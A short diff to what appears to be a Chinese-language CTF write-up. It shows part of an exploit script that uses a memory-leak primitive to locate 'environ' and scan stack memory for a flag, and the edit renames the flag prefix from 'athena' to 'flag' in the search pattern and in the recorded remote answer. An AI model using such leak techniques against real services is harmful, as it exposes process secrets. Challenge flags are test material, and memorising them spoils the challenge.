@@ -116,12 +116,12 @@ environ_addr = resolve_dynsym_sysv(base, b"environ")
 stack_ptr = u64(leak(environ_addr, 8))
 for delta in range(0, 0x40000, 0x400):
     chunk = leak(stack_ptr - delta, 1024)
-    m = re.search(rb"athena\{[^}\n\r\x00]{0,220}\}", chunk)
+    m = re.search(rb"flag\{[^}\n\r\x00]{0,220}\}", chunk)
     if m:
         print(m.group(0)); break
 ```
 
-原文远程结果为 `athena{Hzq7thBYeGiwwXua}`；未在本机复跑。
+原文远程结果为 `flag{Hzq7thBYeGiwwXua}`；未在本机复跑。
 
 ## 变体与关联
 
